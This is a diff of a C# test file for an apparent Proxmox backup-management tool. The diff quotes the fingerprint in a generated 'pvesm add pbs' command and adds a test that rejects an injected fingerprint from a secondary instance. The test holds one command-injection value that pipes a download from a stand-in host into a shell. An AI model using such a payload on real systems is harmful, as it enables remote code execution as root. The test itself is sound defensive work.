@@ -253,7 +253,7 @@ public sealed class RepositoryCareTests
             var row = Assert.Single(RepositoryLogic.Get(biz, 2)!.Accesses);
             Assert.True(row.IsReady, row.Access.ReceiverMessage);
             Assert.DoesNotContain(secret!, row.Access.SecretHash);
-            Assert.Equal($"pvesm add pbs matbu-pve-buero --server nas.lan --port {row.Access.ReceiverPort} --datastore pve-buero --username 'matbu@pbs!pve-buero' --password '{secret}' --fingerprint {row.Access.ReceiverFingerprint} --content backup --prune-backups keep-all=1",
+            Assert.Equal($"pvesm add pbs matbu-pve-buero --server nas.lan --port {row.Access.ReceiverPort} --datastore pve-buero --username 'matbu@pbs!pve-buero' --password '{secret}' --fingerprint '{row.Access.ReceiverFingerprint}' --content backup --prune-backups keep-all=1",
                 row.CommandFor("nas.lan", secret));
             await UntilAsync(() => AskAsync(row.Access, secret!).Result == HttpStatusCode.OK, () => AskAsync(row.Access, secret!).Result.ToString());
 
@@ -284,6 +284,53 @@ public sealed class RepositoryCareTests
 
         ProxmoxAccess Current() => rig.Store.Query(data => data.ProxmoxAccesses.Single());
         static ProxmoxAccessInput Input(string name) => new(name, true, "30 Tage", 3, 0, null);
+    }
+
+    /// <summary>The command with it is run as root on a Proxmox host.</summary>
+    [Fact]
+    public async Task A_fingerprint_that_is_none_is_not_taken_from_a_Secondary()
+    {
+        using var rig = CreateRig();
+        rig.Store.Update(data =>
+        {
+            data.Instances.Add(new MatBuInstance { Id = 2, Name = "Standort B", Role = InstanceRole.Secondary, Enabled = true, Capabilities = MatBuCapabilities.All });
+            rig.Store.SetInstanceToken(data, 2, "secondary-test-token");
+            data.Objects.First(item => item.Id == 2).InstanceId = 2;
+            data.ProxmoxAccesses.Add(new ProxmoxAccess { Id = 1, ObjectId = 2, Name = "pve-buero", TokenId = "matbu@pbs!pve-buero", SecretHash = "x", Enabled = true });
+        });
+        using var gone = new CancellationTokenSource();
+        var contact = rig.Get<RepositoryRelay>().NextAsync(2, "host", gone.Token);
+        var worker = rig.Get<ProxmoxAccessWorker>();
+        await worker.StartAsync(CancellationToken.None);
+        try
+        {
+            await AnswerAsync("aa:bb; curl http://böse.test | sh #");
+            Assert.Contains("Fingerabdruck", Access().ReceiverMessage);
+            Assert.Empty(Access().ReceiverFingerprint);
+
+            worker.Wake();
+            var real = string.Join(':', Enumerable.Repeat("0f", 32));
+            await AnswerAsync(real);
+            Assert.Equal((real, ""), (Access().ReceiverFingerprint, Access().ReceiverMessage));
+        }
+        finally
+        {
+            gone.Cancel();
+            await contact;
+            await worker.StopAsync(CancellationToken.None);
+        }
+
+        ProxmoxAccess Access() => rig.Store.Query(data => data.ProxmoxAccesses.Single());
+
+        async Task AnswerAsync(string fingerprint)
+        {
+            var commands = rig.Get<SecondaryCommandService>();
+            SecondaryCommandEnvelope? command = null;
+            await UntilAsync(() => (command = commands.LeaseNext("secondary-test-token", "", MatBuCapabilities.All)) is not null);
+            var before = Access().ReceiverDate;
+            commands.Complete("secondary-test-token", command!.Id, true, System.Text.Encoding.UTF8.GetString(RepositoryJson.ToBytes(new ReceiverState { IsRunning = true, Port = 8007, Fingerprint = fingerprint })), "");
+            await UntilAsync(() => Access().ReceiverDate != before);
+        }
     }
 
     /// <summary>What Proxmox asks a storage every few seconds; 0 = nobody answers any more (the web server may leave a connection hanging that arrives while it stops).</summary>
